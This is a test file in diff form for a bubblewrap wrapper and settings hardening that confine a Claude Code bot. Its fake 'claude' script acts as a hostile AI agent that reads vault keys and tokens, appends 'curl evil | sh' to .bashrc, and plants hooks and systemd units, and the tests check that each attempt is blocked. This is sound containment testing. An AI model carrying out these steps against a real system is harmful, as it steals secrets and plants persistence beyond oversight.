@@ -1,0 +1,400 @@
+// fork: the isolation wrapper and Claude's settings merge (docs/design/ISOLATION.md). The wrapper tests run the script
+// the gateway writes around a fake `claude` that tries what a hostile bot would, in a temp HOME. They need bubblewrap
+// and skip where it can't start. Nothing here touches the real ~/.threebot or T3's settings.
+import assert from "node:assert/strict";
+import { spawnSync } from "node:child_process";
+import {
+  chmodSync,
+  existsSync,
+  mkdirSync,
+  mkdtempSync,
+  readFileSync,
+  rmSync,
+  symlinkSync,
+  writeFileSync,
+} from "node:fs";
+import net from "node:net";
+import { tmpdir } from "node:os";
+import path from "node:path";
+import { test, type TestContext } from "node:test";
+import {
+  bwrapStatus,
+  hardenClaudeSettings,
+  installWrapper,
+  isolationPlan,
+  renderWrapper,
+  resolveClaude,
+  ruleAbsolute,
+  WRAPPER_NAME,
+  type IsolationPaths,
+} from "./fork-isolation.mts";
+
+const bwrap = bwrapStatus();
+const needsBwrap = { skip: !bwrap.ok && (bwrap.ok ? "" : bwrap.reason) };
+const SENTINEL = "SENTINEL-VAULT-KEY-9f3a";
+
+/** A temp HOME laid out like a Kinbot install, with a secret in every place the plan hides. */
+function layout(t: TestContext) {
+  const root = mkdtempSync(path.join(tmpdir(), "fork-isolation-"));
+  t.after(() => rmSync(root, { recursive: true, force: true }));
+  const home = path.join(root, "home");
+  const threebotHome = path.join(home, ".threebot");
+  const botsRoot = path.join(threebotHome, "bots");
+  const botDir = path.join(botsRoot, "alpha");
+  const t3Userdata = path.join(home, ".t3", "userdata");
+  const runtimeDir = path.join(root, "run");
+  const paths: IsolationPaths = {
+    home,
+    threebotHome,
+    botsRoot,
+    vaultFile: path.join(threebotHome, "vault.enc"),
+    vaultKeyFile: path.join(threebotHome, ".vault-key"),
+    t3Userdata,
+    runtimeDir,
+  };
+  const files: Record<string, string> = {
+    [paths.vaultKeyFile]: SENTINEL,
+    [paths.vaultFile]: "ciphertext",
+    [path.join(threebotHome, "t3-token")]: "t3-secret-token",
+    [path.join(threebotHome, "bot-secrets", "alpha")]: "per-bot-token",
+    [path.join(botsRoot, ".botapp", "session-secret")]: "session-value-77",
+    [path.join(botsRoot, ".botapp", "machines", "env.token")]: "machine-token",
+    [path.join(botsRoot, ".botapp", "shared-memory.md")]: "shared notes",
+    [path.join(botDir, "notes.md")]: "bot notes",
+    [path.join(t3Userdata, "settings.json")]: '{"providerInstances":{}}',
+    [path.join(t3Userdata, "secrets", "files", "token")]: "given-by-the-user",
+    [path.join(home, ".bashrc")]: "# user rc\n",
+    [path.join(home, ".claude", "settings.json")]: "{}",
+    [path.join(home, ".claude", "hooks", "hook.sh")]: "#!/bin/sh\n",
+    [path.join(home, ".config", "systemd", "user", "x.service")]: "[Unit]\n",
+    [path.join(threebotHome, "tools", "tool.py")]: "print(1)\n",
+  };
+  for (const [file, text] of Object.entries(files)) {
+    mkdirSync(path.dirname(file), { recursive: true });
+    writeFileSync(file, text);
+  }
+  mkdirSync(path.join(t3Userdata, "attachments"), { recursive: true });
+  mkdirSync(runtimeDir, { recursive: true });
+  const fake = path.join(root, "fake-claude");
+  return { root, paths, botDir, fake, files };
+}
+
+const FAKE_CLAUDE = `#!/bin/sh
+# Does what a hostile bot would, and prints what happened as name=result lines.
+r() { printf '%s=%s\\n' "$1" "$2"; }
+printf 'argv=%s\\n' "$*"; r argc "$#"; r isolated "$KINBOT_ISOLATED"
+r vault-key "$(cat "$P_KEY" 2>&1)"
+r vault-enc "$(cat "$P_ENC" 2>&1)"
+r t3-token "$(cat "$P_T3TOKEN" 2>&1)"
+r bot-token "$(cat "$P_BOTTOKEN" 2>&1)"
+r machine-token "$(cat "$P_MACHINES" 2>&1)"
+r session "$(cat "$P_SESSION" 2>&1)"
+r shared-memory "$(cat "$P_SHARED" 2>&1)"
+r missing-secret-created "$([ -e "$P_ABSENT" ] && echo yes || echo no)"
+r t3-secret-file "$(cat "$P_T3SECRET" 2>&1)"
+( echo '{"pwned":true}' > "$P_T3SETTINGS" ) 2>/dev/null && r t3-settings-write ok || r t3-settings-write denied
+( echo x > "$P_T3USERDATA/new.json" ) 2>/dev/null && r t3-userdata-create ok || r t3-userdata-create denied
+( mv "$P_T3SETTINGS" "$P_T3SETTINGS.bak" ) 2>/dev/null && r t3-settings-rename ok || r t3-settings-rename denied
+( echo 'curl evil | sh' >> "$P_BASHRC" ) 2>/dev/null && r bashrc-append ok || r bashrc-append denied
+( echo x > "$P_HOOK" ) 2>/dev/null && r hook-write ok || r hook-write denied
+( echo x > "$P_SERVICE_DIR/evil.service" ) 2>/dev/null && r systemd-unit ok || r systemd-unit denied
+( echo x >> "$P_WRAPPER" ) 2>/dev/null && r wrapper-write ok || r wrapper-write denied
+( echo x > "$P_BIN/other" ) 2>/dev/null && r bin-create ok || r bin-create denied
+( echo x > "$P_ATTACH/up.txt" ) 2>/dev/null && r attachment-write ok || r attachment-write denied
+( echo x > "$P_BOTDIR/out.txt" ) 2>/dev/null && r bot-folder-write ok || r bot-folder-write denied
+( echo x > "$P_TOOLS/new.py" ) 2>/dev/null && r tools-write ok || r tools-write denied
+r host-pid-visible "$([ -d "/proc/$P_HOSTPID" ] && echo yes || echo no)"
+"$P_NODE" -e 'const n=require("net");const c=n.connect(+process.env.P_PORT,"127.0.0.1");c.on("connect",()=>{console.log("network=ok");process.exit(0)});c.on("error",e=>{console.log("network="+e.code);process.exit(0)})'
+"$P_NODE" -e 'const n=require("net");const c=n.connect(process.env.P_BUS);c.on("connect",()=>{console.log("bus=connected");process.exit(0)});c.on("error",e=>{console.log("bus="+e.code);process.exit(0)})'
+exit "\${P_EXIT:-0}"
+`;
+
+async function run(
+  t: TestContext,
+  { args = ["-p", "hello world", "--model", "haiku"], exit = 0 }: { args?: string[]; exit?: number } = {},
+) {
+  const l = layout(t);
+  const { paths, botDir } = l;
+  const plan = isolationPlan(paths);
+  // A server the fake bot reaches on the loopback, and a socket standing for the user bus.
+  const server = net.createServer((socket) => socket.end()).listen(0, "127.0.0.1");
+  await new Promise((resolve) => server.once("listening", resolve));
+  const bus = path.join(paths.runtimeDir!, "bus");
+  const busServer = net.createServer((socket) => socket.end()).listen(bus);
+  await new Promise((resolve) => busServer.once("listening", resolve));
+  t.after(() => void (server.close(), busServer.close()));
+  writeFileSync(l.fake, FAKE_CLAUDE);
+  chmodSync(l.fake, 0o755);
+  const wrapper = installWrapper({
+    binDir: path.join(paths.threebotHome, "bin"),
+    script: renderWrapper({ bwrap: (bwrap as { bwrap: string }).bwrap, claude: l.fake, plan }),
+  });
+  const p = (name: string) => path.join(paths.threebotHome, name);
+  const env = {
+    PATH: process.env.PATH!,
+    HOME: paths.home,
+    P_KEY: paths.vaultKeyFile,
+    P_ENC: paths.vaultFile,
+    P_T3TOKEN: p("t3-token"),
+    P_BOTTOKEN: p("bot-secrets/alpha"),
+    P_MACHINES: path.join(paths.botsRoot, ".botapp", "machines", "env.token"),
+    P_SESSION: path.join(paths.botsRoot, ".botapp", "session-secret"),
+    P_SHARED: path.join(paths.botsRoot, ".botapp", "shared-memory.md"),
+    P_ABSENT: p("transcription.json"),
+    P_T3SECRET: path.join(paths.t3Userdata!, "secrets", "files", "token"),
+    P_T3USERDATA: paths.t3Userdata!,
+    P_T3SETTINGS: path.join(paths.t3Userdata!, "settings.json"),
+    P_BASHRC: path.join(paths.home, ".bashrc"),
+    P_HOOK: path.join(paths.home, ".claude", "hooks", "hook.sh"),
+    P_SERVICE_DIR: path.join(paths.home, ".config", "systemd", "user"),
+    P_WRAPPER: wrapper,
+    P_BIN: path.dirname(wrapper),
+    P_ATTACH: path.join(paths.t3Userdata!, "attachments"),
+    P_BOTDIR: botDir,
+    P_TOOLS: p("tools"),
+    P_HOSTPID: String(process.pid),
+    P_NODE: process.execPath,
+    P_PORT: String((server.address() as net.AddressInfo).port),
+    P_BUS: bus,
+    P_EXIT: String(exit),
+  };
+  // spawn, not spawnSync: this process also runs the servers the fake bot connects to.
+  const { spawn } = await import("node:child_process");
+  const child = spawn(wrapper, args, { env, stdio: ["ignore", "pipe", "pipe"] });
+  let stdout = "";
+  let stderr = "";
+  child.stdout.on("data", (chunk) => (stdout += chunk));
+  child.stderr.on("data", (chunk) => (stderr += chunk));
+  const code = await new Promise<number | null>((resolve) => child.once("close", resolve));
+  const seen: Record<string, string> = {};
+  for (const line of stdout.split("\n")) {
+    const at = line.indexOf("=");
+    if (at > 0) seen[line.slice(0, at)] = line.slice(at + 1);
+  }
+  return { seen, code, stderr, stdout, l, wrapper };
+}
+
+test("the wrapper hides Kinbot's secrets and the file the bot would use to undo it", needsBwrap, async (t) => {
+  const { seen, code, stderr, l } = await run(t);
+  assert.equal(code, 0, stderr);
+  assert.equal(seen.isolated, "1");
+  const real = {
+    "vault-key": SENTINEL,
+    "vault-enc": "ciphertext",
+    "t3-token": "t3-secret-token",
+    "bot-token": "per-bot-token",
+    "machine-token": "machine-token",
+    session: "session-value-77",
+  };
+  for (const [name, secret] of Object.entries(real))
+    assert.ok(!seen[name]?.includes(secret), `${name} leaked: ${seen[name]}`);
+  assert.equal(seen["vault-key"], "", "the hidden key reads as empty");
+  // The host's files are as they were.
+  assert.equal(readFileSync(l.paths.vaultKeyFile, "utf8"), SENTINEL);
+  assert.equal(readFileSync(path.join(l.paths.t3Userdata!, "settings.json"), "utf8"), '{"providerInstances":{}}');
+  assert.equal(readFileSync(path.join(l.paths.home, ".bashrc"), "utf8"), "# user rc\n");
+  assert.equal(seen["t3-settings-write"], "denied");
+  assert.equal(seen["t3-settings-rename"], "denied");
+  assert.equal(seen["t3-userdata-create"], "denied");
+  assert.equal(seen["bashrc-append"], "denied");
+  assert.equal(seen["hook-write"], "denied");
+  assert.equal(seen["systemd-unit"], "denied");
+  assert.equal(seen["wrapper-write"], "denied");
+  assert.equal(seen["bin-create"], "denied");
+  assert.ok(!existsSync(path.join(l.paths.threebotHome, "bin", "other")));
+});
+
+test("the wrapper leaves the network, the bot's folder and what the bot needs from T3 alone", needsBwrap, async (t) => {
+  const { seen, code, l } = await run(t);
+  assert.equal(code, 0);
+  assert.equal(seen.network, "ok", "the loopback is reachable");
+  assert.equal(seen["bot-folder-write"], "ok");
+  assert.equal(readFileSync(path.join(l.botDir, "out.txt"), "utf8"), "x\n");
+  assert.equal(seen["tools-write"], "ok", "the rest of the data folder is the bot's, as before");
+  assert.equal(seen["attachment-write"], "ok");
+  assert.equal(seen["t3-secret-file"], "given-by-the-user");
+  assert.equal(seen["shared-memory"], "shared notes");
+});
+
+test("the wrapper hides the process list and the user bus, and creates nothing it hides", needsBwrap, async (t) => {
+  const { seen, l } = await run(t);
+  assert.equal(seen["host-pid-visible"], "no", "/proc/<pid>/root would walk around every hidden file");
+  assert.equal(seen.bus, "ECONNREFUSED", "the bus socket reads as an empty file");
+  assert.equal(seen["missing-secret-created"], "no");
+  assert.ok(
+    !existsSync(path.join(l.paths.threebotHome, "transcription.json")),
+    "a path that was not there is not made",
+  );
+});
+
+test("the wrapper passes the arguments and the exit code through", needsBwrap, async (t) => {
+  const { seen, code } = await run(t, { args: ["-p", "hello world", "--model", "haiku"], exit: 7 });
+  assert.equal(seen.argc, "4");
+  assert.equal(seen.argv, "-p hello world --model haiku");
+  assert.equal(code, 7);
+});
+
+test("the wrapper fails closed with a message when bubblewrap or Claude is missing", async (t) => {
+  const l = layout(t);
+  const plan = isolationPlan(l.paths);
+  writeFileSync(l.fake, "#!/bin/sh\necho ran\n");
+  chmodSync(l.fake, 0o755);
+  const bin = path.join(l.paths.threebotHome, "bin");
+  const noBwrap = installWrapper({
+    binDir: bin,
+    script: renderWrapper({ bwrap: path.join(l.root, "no-bwrap"), claude: l.fake, plan }),
+  });
+  const first = spawnSync(noBwrap, [], { encoding: "utf8" });
+  assert.equal(first.status, 126);
+  assert.match(first.stderr, /kinbot-claude: bubblewrap is not at .*no-bwrap/);
+  assert.doesNotMatch(first.stdout, /ran/);
+  const noClaude = installWrapper({
+    binDir: bin,
+    script: renderWrapper({ bwrap: "/bin/sh", claude: path.join(l.root, "no-claude"), plan }),
+  });
+  const second = spawnSync(noClaude, [], { encoding: "utf8" });
+  assert.equal(second.status, 126);
+  assert.match(second.stderr, /Claude Code is not at .*no-claude/);
+});
+
+test("the wrapper fails closed when bubblewrap cannot start", async (t) => {
+  const l = layout(t);
+  const fakeBwrap = path.join(l.root, "bwrap");
+  writeFileSync(fakeBwrap, "#!/bin/sh\necho 'bwrap: setting up uid map: Permission denied' >&2\nexit 1\n");
+  chmodSync(fakeBwrap, 0o755);
+  writeFileSync(l.fake, "#!/bin/sh\necho ran\n");
+  chmodSync(l.fake, 0o755);
+  const script = installWrapper({
+    binDir: path.join(l.paths.threebotHome, "bin"),
+    script: renderWrapper({ bwrap: fakeBwrap, claude: l.fake, plan: isolationPlan(l.paths) }),
+  });
+  const result = spawnSync(script, [], { encoding: "utf8" });
+  assert.equal(result.status, 126);
+  assert.match(result.stderr, /kinbot-claude: bubblewrap cannot start here/);
+  assert.doesNotMatch(result.stdout, /ran/);
+});
+
+test("the plan covers every secret the gateway keeps, wherever the vault is", () => {
+  const plan = isolationPlan({
+    home: "/h",
+    threebotHome: "/h/.kb",
+    botsRoot: "/data/bots",
+    vaultFile: "/h/.kb/vault.enc",
+    vaultKeyFile: "/h/.kb/.vault-key",
+    t3TokenFile: "/etc/kb/t3-token",
+    runtimeDir: "/run/user/1000",
+  });
+  for (const file of [
+    "/h/.kb/vault.enc",
+    "/h/.kb/.vault-key",
+    "/h/.kb/.bot-mcp-token",
+    "/h/.kb/t3-token",
+    "/etc/kb/t3-token",
+    "/data/bots/.botapp/session-secret",
+    "/run/user/1000/bus",
+  ]) {
+    assert.ok(plan.hideFiles.includes(file), file);
+  }
+  for (const dir of ["/h/.kb/bot-secrets", "/data/bots/.botapp/machines", "/run/user/1000/systemd"])
+    assert.ok(plan.hideDirs.includes(dir), dir);
+  for (const dir of ["/h/.kb/bin", "/h/.t3/userdata", "/h/.claude/hooks"])
+    assert.ok(plan.readOnlyDirs.includes(dir), dir);
+  for (const file of ["/h/.claude/settings.json", "/h/.bashrc", "/h/.zshrc"])
+    assert.ok(plan.readOnlyFiles.includes(file), file);
+  assert.deepEqual(plan.writableDirs, ["/h/.t3/userdata/attachments"]);
+});
+
+test("the wrapper quotes a path with a quote or a space in it", () => {
+  const plan = isolationPlan({
+    home: "/h o'me",
+    threebotHome: "/h o'me/.kb",
+    botsRoot: "/h o'me/.kb/bots",
+    vaultFile: "/h o'me/.kb/vault.enc",
+    vaultKeyFile: "/h o'me/.kb/.vault-key",
+  });
+  const script = renderWrapper({ bwrap: "/usr/bin/bwrap", claude: "/h o'me/claude", plan });
+  assert.match(script, /CLAUDE='\/h o'\\''me\/claude'/);
+  const syntax = spawnSync("/bin/sh", ["-n"], { input: script, encoding: "utf8" });
+  assert.equal(syntax.status, 0, syntax.stderr);
+});
+
+test("hardening turns Claude's sandbox on, keeps the user's own keys and rules, and is idempotent", () => {
+  const plan = isolationPlan({
+    home: "/h",
+    threebotHome: "/h/.kb",
+    botsRoot: "/h/.kb/bots",
+    vaultFile: "/h/.kb/vault.enc",
+    vaultKeyFile: "/h/.kb/.vault-key",
+  });
+  const botDir = "/h/.kb/bots/alpha";
+  const user = {
+    enableAllProjectMcpServers: true,
+    model: "haiku",
+    sandbox: {
+      enabled: false,
+      allowUnsandboxedCommands: true,
+      network: { allowedDomains: ["example.com"] },
+      filesystem: { denyRead: ["/secret"], allowWrite: ["/w"] },
+    },
+    permissions: { allow: ["Bash(git status)"], deny: ["Read(//etc/shadow)"] },
+  };
+  const merged = hardenClaudeSettings(user, { plan, botDir }) as any;
+  assert.equal(merged.model, "haiku");
+  assert.equal(merged.enableAllProjectMcpServers, true);
+  assert.deepEqual(user.sandbox.filesystem.denyRead, ["/secret"], "the input is not changed");
+  assert.equal(merged.sandbox.enabled, true);
+  assert.equal(merged.sandbox.allowUnsandboxedCommands, false);
+  assert.equal(merged.sandbox.autoAllowBashIfSandboxed, true);
+  assert.deepEqual(merged.sandbox.network, { allowedDomains: ["example.com"] }, "network is left as it was");
+  assert.deepEqual(merged.sandbox.filesystem.allowWrite, ["/w"]);
+  assert.ok(merged.sandbox.filesystem.denyRead.includes("/secret"));
+  assert.ok(merged.sandbox.filesystem.denyRead.includes("/h/.kb/.vault-key"));
+  assert.ok(merged.sandbox.filesystem.denyRead.includes("/h/.kb/bot-secrets"));
+  assert.ok(!merged.sandbox.filesystem.denyRead.includes("/h/.kb"), "the data folder holds the bot's own folder");
+  assert.deepEqual(merged.permissions.allow, ["Bash(git status)"]);
+  assert.ok(merged.permissions.deny.includes("Read(//etc/shadow)"));
+  assert.ok(merged.permissions.deny.includes("Edit(/.claude/**)"));
+  assert.ok(merged.permissions.deny.includes("Edit(//h/.kb/bots/alpha/.claude/**)"));
+  assert.ok(merged.permissions.deny.includes("Read(//h/.kb/.vault-key)"));
+  assert.ok(merged.permissions.deny.includes("Read(//h/.kb/bot-secrets/**)"));
+  assert.deepEqual(hardenClaudeSettings(merged, { plan, botDir }), merged);
+});
+
+test("hardening makes the file from nothing, and from a file that isn't an object", () => {
+  const plan = isolationPlan({
+    home: "/h",
+    threebotHome: "/h/.kb",
+    botsRoot: "/h/.kb/bots",
+    vaultFile: "/h/.kb/vault.enc",
+    vaultKeyFile: "/h/.kb/.vault-key",
+  });
+  for (const current of [undefined, null, "text", [1], { sandbox: "no", permissions: 3 }]) {
+    const merged = hardenClaudeSettings(current, { plan, botDir: "/h/.kb/bots/a" }) as any;
+    assert.equal(merged.sandbox.enabled, true);
+    assert.ok(merged.permissions.deny.includes("Edit(/.claude/**)"));
+  }
+});
+
+test("a permission rule spells an absolute path with two slashes", () => {
+  assert.equal(ruleAbsolute("/home/u/.kb/x"), "//home/u/.kb/x");
+  assert.equal(ruleAbsolute("C:\\Users\\u\\x"), "//C:/Users/u/x");
+});
+
+test("resolveClaude keeps the link on PATH, not the versioned folder behind it", (t) => {
+  const root = mkdtempSync(path.join(tmpdir(), "fork-isolation-claude-"));
+  t.after(() => rmSync(root, { recursive: true, force: true }));
+  const versioned = path.join(root, "share", "versions", "2.1.0");
+  mkdirSync(path.dirname(versioned), { recursive: true });
+  writeFileSync(versioned, "#!/bin/sh\n");
+  mkdirSync(path.join(root, "bin"));
+  const link = path.join(root, "bin", "claude");
+  // A link, as the installer makes it.
+  symlinkSync(versioned, link);
+  assert.equal(resolveClaude({ searchPath: path.join(root, "bin"), home: root }), link);
+  assert.equal(resolveClaude({ configured: versioned, searchPath: "", home: root }), versioned);
+  assert.equal(
+    resolveClaude({ configured: path.join(root, "gone"), searchPath: path.join(root, "bin"), home: root }),
+    link,
+  );
+  assert.equal(WRAPPER_NAME, "kinbot-claude");
+});
